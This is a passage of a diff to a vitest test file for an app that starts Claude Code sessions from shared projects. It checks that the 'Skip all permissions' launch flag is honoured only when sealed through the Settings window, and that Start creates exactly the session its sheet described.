@@ -11,11 +11,26 @@
  * file made with the SYSTEM git; the scan answers a version; the session core
  * records what it is asked. What is REAL: the confirm records and the joins'
  * seal (`electron` mocked with a reversible seal over a scratch `userData`),
- * the settings store and its danger seal (S4, S5, S8), the shared folder's
+ * the settings store and its danger seal (SK1 to SK6, S8), the shared folder's
  * materializer (`../folder.ts`, so the rules are read back from disk), the keys
  * module's accepted-name reader (`../keys-env.ts`), the client's record reader
  * (`../store.ts`, so the setup block always reads back whole), and the adoption
  * check, which asks git for a folder's origin.
+ *
+ * PHASE 379.1 (build/p3791/SPEC.md D1 to D7, §6 rows SK1 to SK7): Start is
+ * never refused for the Skip all permissions default, the ready line is main's
+ * and the argv's, and a press names the line its sheet drew. THE SETTINGS
+ * STORE KEEPS ONE LOAD A PROCESS, as the app does, so the rows that read it
+ * are ordered on purpose: SK2 (a settings file written by hand) is the first
+ * row that asks this file's store, SK3 to SK6, SK8 and SK9 move it only
+ * through the store's own write (`updateSettings`), each from a state it sets
+ * itself, and SK1 (no settings file at all) loads the module graph again over a
+ * fresh `userData` ({@link withFreshGraph}), as a relaunch would. Every press
+ * goes through {@link press}, which holds each answer to Start's three keys
+ * (SK7). THE FIX ROUND adds SK8 (a press from another window while Start makes
+ * the session, or after it) and SK9, which writes an `agents.json` for Claude
+ * Code into this file's scratch `userData` and confirms it through the REAL
+ * overlay store and confirm gate, removing both in a `finally`.
  *
  * `node:child_process` is wrapped so every spawn is recorded and then run: S8
  * reads that no `security` (the keychain tool a sign-in check would run) and no
@@ -31,7 +46,7 @@ import ts from 'typescript';
 import { afterAll, afterEach, describe, expect, it, vi } from 'vitest';
 
 import type { CloneStartInput } from '@shared/ipc/projects';
-import type { SharedReviewPending, SharedSetup } from '@shared/ipc/sharing';
+import type { SharedReviewPending, SharedSetup, SharedStartResult } from '@shared/ipc/sharing';
 import type { CreateSessionInput, Project, Session } from '@shared/types';
 
 const hoisted = vi.hoisted(() => ({
@@ -115,13 +130,19 @@ const GIT_ENV = { ...process.env, GIT_CONFIG_NOSYSTEM: '1', GIT_CONFIG_GLOBAL: '
 const git = (cwd: string, args: string[]): string =>
   realExecFileSync('git', args, { cwd, env: GIT_ENV, stdio: ['ignore', 'pipe', 'pipe'] }).toString().trim();
 
-const setup = await import('../setup');
-const stateFiles = await import('../state-files');
-const keysEnv = await import('../keys-env');
-const storeMod = await import('../store');
-const confirmRecord = await import('../../config/confirm-record');
-const settingsStore = await import('../../settings/store');
+// `let`, because SK1 points them at a fresh module graph for its own run and puts these back after (withFreshGraph).
+let setup = await import('../setup');
+let stateFiles = await import('../state-files');
+let keysEnv = await import('../keys-env');
+let storeMod = await import('../store');
+let confirmRecord = await import('../../config/confirm-record');
+let settingsStore = await import('../../settings/store');
 const credentials = await import('../../credentials');
+// SK9 (the fix round): the agents overlay and its confirm gate, real, over this file's scratch userData.
+const configStore = await import('../../config/store');
+const configPaths = await import('../../config/paths');
+const configConfirm = await import('../../config/confirm');
+const configOverlay = await import('../../config/overlay');
 // The renderer's words file is strings and pure composers alone, so main's test reads it to hold main's spellings equal.
 const rendererCopy = await import('../../../renderer/sharing/sharing-copy');
 
@@ -140,6 +161,12 @@ const REMOTE = 'https://example.invalid/someone/p1.git';
 const JOINED_AT = 1_800_000_000_000;
 const HIS_MEMBER = stateFiles.memberIdOf('his-door-signing-key');
 const VERSION_LINE = '2.1.226 (Claude Code)';
+/** Claude Code's Skip all permissions, spelled here, as the Settings window seals it. */
+const SKIP = '--dangerously-skip-permissions';
+/** Main's ready line when the argv Start would hand holds it (Phase 379.1, D3), spelled here. */
+const SEALED_LINE = 'Starts without permission prompts.';
+/** The parent's refusal, which no longer exists anywhere (SK7). */
+const PARENT_REFUSAL = 'Turn on Skip all permissions for Claude Code in Launch defaults first.';
 
 /** A bare repository with one commit: what the fake engine clones "from the remote". */
 function makeBare(root: string): string {
@@ -237,6 +264,10 @@ class FakeCore {
   readonly projects: Project[] = [];
   readonly created: CreateSessionInput[] = [];
   readonly added: string[] = [];
+  /** SK6: an add the test holds open, so a setting can move while Start waits on it. */
+  hold: Promise<void> | null = null;
+  /** SK8 (the fix round): a create the test holds open, so another window can press while Start makes the session. */
+  createHold: Promise<void> | null = null;
   listProjects(): Project[] {
     return [...this.projects];
   }
@@ -245,6 +276,7 @@ class FakeCore {
   }
   async addProject(path: string): Promise<Project> {
     this.added.push(path);
+    if (this.hold !== null) await this.hold;
     const known = this.projects.find((p) => p.path === path);
     if (known !== undefined) return known;
     const project: Project = { id: `p-${String(this.projects.length + 1)}`, path, name: basename(path) };
@@ -253,7 +285,9 @@ class FakeCore {
   }
   async createSession(input: CreateSessionInput): Promise<Session> {
     this.created.push(input);
-    return { id: `local-${String(this.created.length)}`, name: input.name, projectPath: input.projectPath } as unknown as Session;
+    const id = `local-${String(this.created.length)}`;
+    if (this.createHold !== null) await this.createHold;
+    return { id, name: input.name, projectPath: input.projectPath } as unknown as Session;
   }
 }
 
@@ -313,13 +347,13 @@ function makeWorld(over: { name?: string } = {}): World {
 
 /**
  * The setup's seams over a world. `real` keeps the settings store's own answers
- * for the danger default and the launch defaults; `vault` keeps the keys
- * module's own reader of the second family of slots.
+ * for the launch defaults and the capture default; `vault` keeps the keys
+ * module's own reader of the second family of slots. A fake world's launch
+ * defaults hold Skip all permissions, as a sealed person's do, so its ready
+ * line is main's and every press below names it.
  */
 function depsOf(w: World, real = false, vault = false): Partial<SetupDeps> {
-  const fake: Partial<SetupDeps> = real
-    ? {}
-    : { dangerSealed: () => true, launchArgs: () => ['--dangerously-skip-permissions'], capture: () => false };
+  const fake: Partial<SetupDeps> = real ? {} : { launchArgs: () => [SKIP], capture: () => false };
   if (!vault) fake.keyNames = async () => w.names;
   return {
     ...fake,
@@ -403,6 +437,93 @@ async function readyWorld(over: { name?: string; real?: boolean; names?: string[
   begin(w, over.real === true);
   await until(() => now().ready && row('keys').state === (w.names === null ? 'next' : 'done'));
   return w;
+}
+
+/** Start's answer has exactly these keys, whatever it says (SK7). */
+const START_KEYS = ['ok', 'sentence', 'sessionId'];
+/** A press over a line main does not draw now, or not the line of the press whose session it would be: no sentence (D6, the fix round). */
+const REFUSED_SILENTLY = { ok: false, sessionId: null, sentence: null };
+/** Answers held to {@link START_KEYS} across the whole file. */
+let answersRead = 0;
+
+/**
+ * EVERY PRESS OF THIS FILE: Start over what a sheet read, the version, the
+ * names and the line it drew (Phase 379.1, D6), each answer held to Start's
+ * three keys before it is handed back (SK7).
+ */
+async function press(input: { joinId: string; versionRead: string; namesRead: string[]; lineRead: string | null }): Promise<SharedStartResult> {
+  const answer = await setup.startOrchestrator(input);
+  expect(Object.keys(answer).sort(), `SK7: Start answered ${JSON.stringify(answer)}`).toEqual(START_KEYS);
+  answersRead += 1;
+  return answer;
+}
+
+/** A press over the review main shows now and the line the setup draws now, as a sheet that read both would make. */
+function pressNow(over: { versionRead?: string; namesRead?: string[] } = {}): Promise<SharedStartResult> {
+  const review = setup.review(JOIN_ID);
+  return press({
+    joinId: JOIN_ID,
+    versionRead: over.versionRead ?? review?.version ?? '',
+    namesRead: over.namesRead ?? review?.keyNames ?? [],
+    lineRead: now().line
+  });
+}
+
+/** Until no setup has been published for `ms`: a ready world's passes have settled. */
+async function quiet(w: World, ms = 150): Promise<void> {
+  let last = -1;
+  while (last !== w.setups.length) {
+    last = w.setups.length;
+    await new Promise((resolve) => setTimeout(resolve, ms));
+  }
+}
+
+/** Nothing recorded, kept, materialized or created for the join: a press that started nothing. */
+function nothingStarted(w: World): void {
+  expect(w.core.created).toEqual([]);
+  const records = confirmRecord.readConfirmRecords('x').rows;
+  expect(records[setup.sharedRulesRecordId(JOIN_ID)]).toBeUndefined();
+  expect(records[keysEnv.sharedKeysRecordId(JOIN_ID)]).toBeUndefined();
+  expect(existsSync(join(w.root, 'accepted', `${JOIN_ID}.json`))).toBe(false);
+  expect(existsSync(join(w.home, 'p1', '.tortie-shared'))).toBe(false);
+  expect(setup.setupFor(JOIN_ID)?.started).toBe(false);
+}
+
+/** The setup's seams over a world with the module's OWN settings subscription: the real `onSettingsUpdated` (SK4, SK5). */
+function beginFollowing(w: World): void {
+  const seams: Partial<SetupDeps> = { ...depsOf(w, true) };
+  delete seams.onSettings;
+  setup.configureSetup(seams);
+  setup.onSetup((s) => w.setups.push(s));
+  setup.onReview((p) => w.reviews.push(p));
+  setup.beginSetup(JOIN_ID);
+}
+
+/**
+ * A RELAUNCH'S FIRST LOAD (SK1). The settings store keeps one load for the
+ * life of the process, so a row about a Mac with no settings file at all loads
+ * the module graph again over a fresh `userData` that holds none, runs with
+ * this file's module bindings pointed at that graph, and puts this file's own
+ * back after, whatever happened.
+ */
+async function withFreshGraph(body: () => Promise<void>): Promise<void> {
+  const kept = { userData: hoisted.userData, setup, stateFiles, keysEnv, storeMod, confirmRecord, settingsStore };
+  hoisted.userData = mkdtempSync(join(SCRATCH, 'fresh-'));
+  vi.resetModules();
+  try {
+    setup = await import('../setup');
+    stateFiles = await import('../state-files');
+    keysEnv = await import('../keys-env');
+    storeMod = await import('../store');
+    confirmRecord = await import('../../config/confirm-record');
+    settingsStore = await import('../../settings/store');
+    await body();
+  } finally {
+    setup.resetSetupForTests();
+    confirmRecord.writeConfirmRecords({});
+    ({ setup, stateFiles, keysEnv, storeMod, confirmRecord, settingsStore } = kept);
+    hoisted.userData = kept.userData;
+  }
 }
 
 afterEach(() => {
@@ -684,28 +805,59 @@ describe('S3: a relaunch', () => {
 });
 
 // ---------------------------------------------------------------------------
-// S4: Start refused while the danger default is not sealed
+// SK1, SK2: Start with Skip all permissions off, or written by hand with no
+// seal (Phase 379.1, D1): never refused, the session asks by Claude Code's own
+// rules. The parent refused both with Turn on Skip all permissions….
 // ---------------------------------------------------------------------------
 
-describe('S4: Start needs the sealed danger default', () => {
-  it('S4: a hand-edited settings file with no seal: Start answers the one sentence and Open Launch defaults, records and starts nothing', async () => {
-    writeFileSync(
-      join(hoisted.userData, 'settings.json'),
-      `${JSON.stringify({ version: 1, settings: { launchDefaults: { claude: ['--dangerously-skip-permissions'] } } })}\n`
-    );
+describe('SK1: Start with Skip all permissions off', () => {
+  it('SK1: off, no settings file at all: the ready setup has no line and no refusal, and ONE press records, writes the rules and creates one session with no extra argument', async () => {
+    await withFreshGraph(async () => {
+      expect(existsSync(join(hoisted.userData, 'settings.json'))).toBe(false);
+      const w = await readyWorld({ real: true });
+      expect(settingsStore.getSettings().launchDefaults.claude ?? []).toEqual([]);
+      const ready = now();
+      expect(ready.line).toBeNull();
+      expect(Object.keys(ready)).not.toContain('refusal');
+      const review = setup.review(JOIN_ID);
+      const input = { joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [], lineRead: null };
+      // Two presses at once and one after: one session.
+      const [a, b] = await Promise.all([press(input), press(input)]);
+      const c = await press(input);
+      expect(a).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+      expect(b).toEqual(a);
+      expect(c).toEqual(a);
+      expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+      // Recorded and written exactly as a sealed Start records and writes them.
+      const rules = setup.rulesFilesOf(w.tree?.files ?? []);
+      const records = confirmRecord.readConfirmRecords('x').rows;
+      expect(records[setup.sharedRulesRecordId(JOIN_ID)]).toMatchObject({ hash: stateFiles.rulesVersionOf(rules) });
+      expect(keysEnv.acceptedKeyNames(JOIN_ID)).toEqual(['P379A_API_KEY', 'P379B_TOKEN']);
+      expect(readFileSync(join(w.home, 'p1', '.tortie-shared', 'rules', 'a.md'), 'utf8')).toBe('one\n');
+      expect(now()).toMatchObject({ started: true, line: null });
+    });
+  });
+});
+
+describe('SK2: a hand-edited Skip all permissions reads as off', () => {
+  it('SK2: a settings file written by hand with the flag and no seal: the store drops it and says so once, the file still holds it, the line is null, and Start creates one session without it', async () => {
+    // The first row of this file that asks its settings store: the hand-written file is the store's one load.
+    const settingsFile = join(hoisted.userData, 'settings.json');
+    writeFileSync(settingsFile, `${JSON.stringify({ version: 1, settings: { launchDefaults: { claude: [SKIP] } } })}\n`);
+    hoisted.logs.length = 0;
     const w = await readyWorld({ real: true });
-    expect(now().refusal).toBe(setup.SETUP_START_NEEDS_SKIP);
-    const review = setup.review(JOIN_ID);
-    expect(review).not.toBeNull();
-    const answer = await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [] });
-    expect(answer).toEqual({ ok: false, sessionId: null, sentence: setup.SETUP_START_NEEDS_SKIP, openLaunchDefaults: true });
-    expect(setup.SETUP_START_NEEDS_SKIP).toBe('Turn on Skip all permissions for Claude Code in Launch defaults first.');
-    expect(w.core.created).toEqual([]);
-    const records = confirmRecord.readConfirmRecords('x').rows;
-    expect(records[setup.sharedRulesRecordId(JOIN_ID)]).toBeUndefined();
-    expect(records[keysEnv.sharedKeysRecordId(JOIN_ID)]).toBeUndefined();
-    expect(existsSync(join(w.home, 'p1', '.tortie-shared'))).toBe(false);
-    expect(now().started).toBe(false);
+    expect(settingsStore.getSettings().launchDefaults.claude).toBeUndefined();
+    const onDisk = JSON.parse(readFileSync(settingsFile, 'utf8')) as { settings: { launchDefaults: { claude: string[] } }; dangerSeal?: string };
+    expect(onDisk.settings.launchDefaults.claude).toEqual([SKIP]);
+    expect(onDisk.dangerSeal).toBeUndefined();
+    const warned = hoisted.logs.filter((l) => l[0] === 'warn' && String(l[1]).includes('that decide what runs'));
+    expect(warned).toHaveLength(1);
+    expect(String(warned[0]?.[1])).toContain(`ignoring 1 setting(s) that decide what runs and were not set in Tortie's Settings window: claude ${SKIP}.`);
+    expect(now().line).toBeNull();
+    const answer = await pressNow();
+    expect(answer).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+    expect(now().started).toBe(true);
   });
 });
 
@@ -714,11 +866,20 @@ describe('S4: Start needs the sealed danger default', () => {
 // ---------------------------------------------------------------------------
 
 describe('S5: Start', () => {
-  it('S5: with the default sealed by the settings store\'s own write, ONE press records the rules and the names, writes the rules and creates one session', async () => {
-    settingsStore.updateSettings({ launchDefaults: { claude: ['--dangerously-skip-permissions'] } });
-    expect(settingsStore.getSettings().launchDefaults.claude).toEqual(['--dangerously-skip-permissions']);
-    const w = await readyWorld({ real: true });
-    expect(now().refusal).toBeNull();
+  it('SK3 (S5 extended): with Skip all permissions sealed by the settings store\'s own write, the ready line is main\'s, and ONE press over it records the rules and the names, writes the rules and creates one session with the flag', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    expect(settingsStore.getSettings().launchDefaults.claude).toEqual([SKIP]);
+    const w = makeWorld();
+    w.tree = treeOf(RULES_V1, ['553']);
+    w.names = ['P379A_API_KEY', 'P379B_TOKEN'];
+    begin(w, true);
+    // While a row Start needs still runs there is no line.
+    expect(now().ready).toBe(false);
+    expect(now().line).toBeNull();
+    await until(() => now().ready && row('keys').state === 'done');
+    expect(now().line).toBe(SEALED_LINE);
+    expect(setup.SETUP_STARTS_WITHOUT_PROMPTS).toBe(SEALED_LINE);
+    expect(Object.keys(now())).not.toContain('refusal');
     const review = setup.review(JOIN_ID);
     const rules = setup.rulesFilesOf(w.tree?.files ?? []);
     expect(review?.version).toBe(stateFiles.rulesVersionOf(rules));
@@ -727,23 +888,23 @@ describe('S5: Start', () => {
       ['rules/shapes/build.js', null, 'const x = 1;\n']
     ]);
     expect(review?.keyNames).toEqual(['P379A_API_KEY', 'P379B_TOKEN']);
-    // Two presses at once and one after: one session.
-    const input = { joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [] };
+    // Two presses at once and one after, each over the line the sheet drew: one session.
+    const input = { joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [], lineRead: now().line };
     // THE FIX ROUND (lens C): every window is told ONCE that Start made the session, so the main window opens it
     // whichever window pressed Start.
     const startedTold: unknown[] = [];
     const offStarted = setup.onStarted((s) => startedTold.push(s));
-    const [a, b] = await Promise.all([setup.startOrchestrator(input), setup.startOrchestrator(input)]);
-    const c = await setup.startOrchestrator(input);
+    const [a, b] = await Promise.all([press(input), press(input)]);
+    const c = await press(input);
     offStarted();
-    expect(a).toEqual({ ok: true, sessionId: 'local-1', sentence: null, openLaunchDefaults: false });
+    expect(a).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
     expect(b).toEqual(a);
     expect(c).toEqual(a);
     expect(startedTold).toEqual([{ joinId: JOIN_ID, sessionId: 'local-1' }]);
-    expect(w.core.created).toEqual([
-      { name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: ['--dangerously-skip-permissions'] }
-    ]);
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: [SKIP] }]);
     expect(now().started).toBe(true);
+    // Once it started there is no line.
+    expect(now().line).toBeNull();
     expect(setup.setupRecordOf(w.record.setup)).toMatchObject({ started: true, session: 'local-1' });
     // The records, sealed: the version's hash and file list, the names by the keys module's one composer.
     const records = confirmRecord.readConfirmRecords('x').rows;
@@ -761,11 +922,10 @@ describe('S5: Start', () => {
 
   it('S5: a rules version or a name that moved since the sheet read it is refused with the notice\'s words, nothing recorded', async () => {
     const w = await readyWorld();
-    const review = setup.review(JOIN_ID);
-    const stale = await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: 'f'.repeat(64), namesRead: review?.keyNames ?? [] });
-    expect(stale).toEqual({ ok: false, sessionId: null, sentence: `${FROM} changed a rule.`, openLaunchDefaults: false });
-    const unread = await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: ['P379A_API_KEY'] });
-    expect(unread).toEqual({ ok: false, sessionId: null, sentence: `${FROM} sent 1 new key.`, openLaunchDefaults: false });
+    const stale = await pressNow({ versionRead: 'f'.repeat(64) });
+    expect(stale).toEqual({ ok: false, sessionId: null, sentence: `${FROM} changed a rule.` });
+    const unread = await pressNow({ namesRead: ['P379A_API_KEY'] });
+    expect(unread).toEqual({ ok: false, sessionId: null, sentence: `${FROM} sent 1 new key.` });
     expect(w.core.created).toEqual([]);
   });
 
@@ -784,7 +944,7 @@ describe('S5: Start', () => {
     const shown = setup.review(JOIN_ID);
     expect(shown?.version).not.toBe(before);
     expect(shown?.version).toBe(stateFiles.rulesVersionOf(setup.rulesFilesOf(w.tree.files)));
-    expect((await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: shown?.version ?? '', namesRead: shown?.keyNames ?? [] })).ok).toBe(true);
+    expect((await pressNow({ versionRead: shown?.version ?? '', namesRead: shown?.keyNames ?? [] })).ok).toBe(true);
     expect(setup.acceptedRulesVersion(JOIN_ID)).toBe(shown?.version);
     expect(readFileSync(join(w.home, 'p1', '.tortie-shared', 'rules', 'a.md'), 'utf8')).toBe('one more\n');
   });
@@ -793,9 +953,335 @@ describe('S5: Start', () => {
     const w = makeWorld();
     begin(w);
     expect(now().ready).toBe(false);
-    const answer = await setup.startOrchestrator({ joinId: JOIN_ID, versionRead: '', namesRead: [] });
+    const answer = await press({ joinId: JOIN_ID, versionRead: '', namesRead: [], lineRead: now().line });
     expect(answer.ok).toBe(false);
     expect(w.core.created).toEqual([]);
+  });
+
+  it('SK3: the line is the argv\'s alone: Skip all permissions draws it, among other flags too; no flag, allowing bypass inside the session, or a permission mode draws none', () => {
+    expect(setup.startLineOf([SKIP])).toBe(SEALED_LINE);
+    expect(setup.startLineOf(['--permission-mode', 'acceptEdits', SKIP])).toBe(SEALED_LINE);
+    expect(setup.startLineOf([])).toBeNull();
+    expect(setup.startLineOf(['--allow-dangerously-skip-permissions'])).toBeNull();
+    expect(setup.startLineOf(['--permission-mode', 'acceptEdits'])).toBeNull();
+    expect(setup.startLineOf(['--permission-mode', 'plan'])).toBeNull();
+  });
+
+  it('SK3: a world whose launch args answer none while the store holds Skip sealed draws no line: the line is the argv\'s, never Launch defaults\' own list', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    expect(settingsStore.getSettings().launchDefaults.claude).toEqual([SKIP]);
+    const w = makeWorld();
+    w.tree = treeOf(RULES_V1, ['553']);
+    w.names = ['P379A_API_KEY'];
+    setup.configureSetup({ ...depsOf(w, true), launchArgs: () => [] });
+    setup.beginSetup(JOIN_ID);
+    await until(() => now().ready && row('keys').state === 'done');
+    expect(now().line).toBeNull();
+    // And the press over that face starts the session the face described: no flag.
+    expect(await pressNow()).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+  });
+});
+
+// ---------------------------------------------------------------------------
+// SK4: the line follows Launch defaults while the sheet is open (D5)
+// ---------------------------------------------------------------------------
+
+describe('SK4: the line follows Launch defaults', () => {
+  it('SK4: with the module\'s own settings subscription, a ready setup with Skip off publishes no line; sealing Skip publishes exactly one more setup, holding the line, and taking it off one more, with none; nothing recorded or created', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    const w = makeWorld();
+    w.tree = treeOf(RULES_V1, ['553']);
+    w.names = ['P379A_API_KEY', 'P379B_TOKEN'];
+    beginFollowing(w);
+    await until(() => now().ready && row('keys').state === 'done');
+    await quiet(w);
+    expect(w.setups.at(-1)?.ready).toBe(true);
+    expect(w.setups.at(-1)?.line).toBeNull();
+    const before = w.setups.length;
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)?.line).toBe(SEALED_LINE);
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    expect(w.setups.length).toBe(before + 2);
+    expect(w.setups.at(-1)?.line).toBeNull();
+    nothingStarted(w);
+  });
+});
+
+// ---------------------------------------------------------------------------
+// SK5, SK6: a press never starts a session the sheet did not describe (D6)
+// ---------------------------------------------------------------------------
+
+describe('SK5: a press names the line its sheet drew', () => {
+  it('SK5: drawn off, then sealed, a press naming no line answers no session and no sentence, records nothing and sends the setup again holding the line; the reverse likewise; then a press naming the line main holds starts one session whose argv matches it', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    // This world's settings listener publishes nothing, so the publish read below is the press's own.
+    const w = await readyWorld({ real: true });
+    await quiet(w);
+    const review = setup.review(JOIN_ID);
+    const read = { joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [] };
+
+    // Drawn off, then sealed in Settings.
+    const drawnOff = now();
+    expect(drawnOff.line).toBeNull();
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    let before = w.setups.length;
+    expect(await press({ ...read, lineRead: drawnOff.line })).toEqual(REFUSED_SILENTLY);
+    nothingStarted(w);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)?.line).toBe(SEALED_LINE);
+
+    // Drawn sealed, then taken off: a session with prompts the sheet said would have none is one it did not describe too.
+    const drawnSealed = now();
+    expect(drawnSealed.line).toBe(SEALED_LINE);
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    before = w.setups.length;
+    expect(await press({ ...read, lineRead: drawnSealed.line })).toEqual(REFUSED_SILENTLY);
+    nothingStarted(w);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)?.line).toBeNull();
+
+    // A line no sheet of main's drew is no line either.
+    expect(await press({ ...read, lineRead: 'Starts without permission prompts' })).toEqual(REFUSED_SILENTLY);
+    nothingStarted(w);
+
+    // Sealed again: the press naming the line main holds starts ONE session, and its argv is the one that line came from.
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    const held = now().line;
+    expect(held).toBe(SEALED_LINE);
+    expect(await press({ ...read, lineRead: held })).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: [SKIP] }]);
+  });
+
+  it('SK5: the setup is sent again on such a press even when the settings change already sent it, so a window that holds an older one is moved to the line its next press carries', async () => {
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    const w = makeWorld();
+    w.tree = treeOf(RULES_V1, ['553']);
+    w.names = ['P379A_API_KEY', 'P379B_TOKEN'];
+    beginFollowing(w);
+    await until(() => now().ready && row('keys').state === 'done');
+    await quiet(w);
+    const drawnOff = now();
+    expect(drawnOff.line).toBeNull();
+    // The module's own subscription publishes the sealed line once ...
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    const told = w.setups.length;
+    expect(w.setups.at(-1)?.line).toBe(SEALED_LINE);
+    // ... and a press over the line drawn before it is refused and sends it once more.
+    const review = setup.review(JOIN_ID);
+    expect(await press({ joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [], lineRead: drawnOff.line })).toEqual(REFUSED_SILENTLY);
+    expect(w.setups.length).toBe(told + 1);
+    expect(w.setups.at(-1)?.line).toBe(SEALED_LINE);
+    nothingStarted(w);
+    // The reason is logged as a reason word, never a flag.
+    const said = hoisted.logs.filter((l) => String(l[1]).includes('launch defaults moved'));
+    expect(said.length).toBeGreaterThan(0);
+    for (const line of said) expect(JSON.stringify(line)).not.toContain(SKIP);
+  });
+});
+
+describe('SK6: the launch defaults are asked for again right before the create', () => {
+  /** A ready world under the real store at `skip`, its project add held open by the test. */
+  async function heldWorld(skip: boolean): Promise<{ w: World; release: () => void }> {
+    settingsStore.updateSettings({ launchDefaults: { claude: skip ? [SKIP] : [] } });
+    const w = await readyWorld({ real: true });
+    await quiet(w);
+    let release: () => void = () => undefined;
+    w.core.hold = new Promise<void>((resolve) => {
+      release = resolve;
+    });
+    return { w, release: () => release() };
+  }
+
+  // THE FIX ROUND (lens B): the build before read the launch defaults once, at the press, and created WITH the flag
+  // here, where the parent's second read created without it. Neither is the session the sheet then drew.
+  it('SK6 (the fix round): drawn sealed and pressed over the line, Skip taken off while Start waits on the project: no session and no sentence, the setup is sent again with no line, and the next press, over no line, starts one session with no extra argument', async () => {
+    const { w, release } = await heldWorld(true);
+    expect(now().line).toBe(SEALED_LINE);
+    const pending = pressNow();
+    await until(() => w.core.added.length === 1);
+    settingsStore.updateSettings({ launchDefaults: { claude: [] } });
+    expect(settingsStore.getSettings().launchDefaults.claude ?? []).toEqual([]);
+    const before = w.setups.length;
+    release();
+    expect(await pending).toEqual(REFUSED_SILENTLY);
+    expect(w.core.created).toEqual([]);
+    expect(now().started).toBe(false);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)?.line).toBeNull();
+    // The next press, over the face sent again, starts what that face describes.
+    expect(await pressNow()).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude' }]);
+  });
+
+  it('SK6 (the fix round): drawn off and pressed over no line, Skip sealed while Start waits on the project: no session and no sentence, the setup is sent again holding the line, and the next press, over it, starts one session with the flag', async () => {
+    const { w, release } = await heldWorld(false);
+    expect(now().line).toBeNull();
+    const pending = pressNow();
+    await until(() => w.core.added.length === 1);
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP] } });
+    expect(settingsStore.getSettings().launchDefaults.claude).toEqual([SKIP]);
+    const before = w.setups.length;
+    release();
+    expect(await pending).toEqual(REFUSED_SILENTLY);
+    expect(w.core.created).toEqual([]);
+    expect(w.setups.length).toBe(before + 1);
+    expect(w.setups.at(-1)?.line).toBe(SEALED_LINE);
+    expect(await pressNow()).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([{ name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: [SKIP] }]);
+  });
+
+  it('SK6 (the fix round): a change that keeps the line while Start waits on the project is the later read, as the parent\'s create was: Auto-accept edits added beside Skip reaches the session', async () => {
+    const { w, release } = await heldWorld(true);
+    const pending = pressNow();
+    await until(() => w.core.added.length === 1);
+    settingsStore.updateSettings({ launchDefaults: { claude: [SKIP, '--permission-mode acceptEdits'] } });
+    release();
+    expect(await pending).toEqual({ ok: true, sessionId: 'local-1', sentence: null });
+    expect(w.core.created).toEqual([
+      { name: 'orchestrator', projectPath: join(w.home, 'p1'), agent: 'claude', extraArgs: [SKIP, '--permission-mode', 'acceptEdits'] }
+    ]);
+  });
+});
+
+describe('SK8: a press from another window while Start makes the session, or after it', () => {
+  /** A ready world under the real store at `skip`, its create held open by the test once the first press asks for it. */
+  async function heldCreate(skip: boolean): Promise<{ w: World; release: () => void; read: { joinId: string; versionRead: string; namesRead: string[] } }> {
+    settingsStore.updateSettings({ launchDefaults: { claude: skip ? [SKIP] : [] } });
+    const w = await readyWorld({ real: true });
+    await quiet(w);
+    let release: () => void = () => undefined;
+    w.core.createHold = new Promise<void>((resolve) => {
+      release = resolve;
+    });
+    const review = setup.review(JOIN_ID);
+    return { w, release: () => release(), read: { joinId: JOIN_ID, versionRead: review?.version ?? '', namesRead: review?.keyNames ?? [] } };
+  }
+
+  // THE FIX ROUND (lens A): a press while another ran was handed that press's promise whatever line it named, so a
+  // window whose face drew no line was answered ok for a session holding the flag, and the reverse.
+  it('SK8 (the fix round): drawn sealed, one window presses over the line; Skip is taken off while the create runs; the other window, whose face then drew no line, is refused with no sentence and the setup is sent again, while a press over the first line is the first press; once the session started, a press over no line is refused and one over its line is answered with it', async () => {
+    const { w, release, read } = await heldCreate(true);
+    const first = press({ ...read, lineRead: SEALED_LINE });
+    await until(() => w.core.created.length === 1);
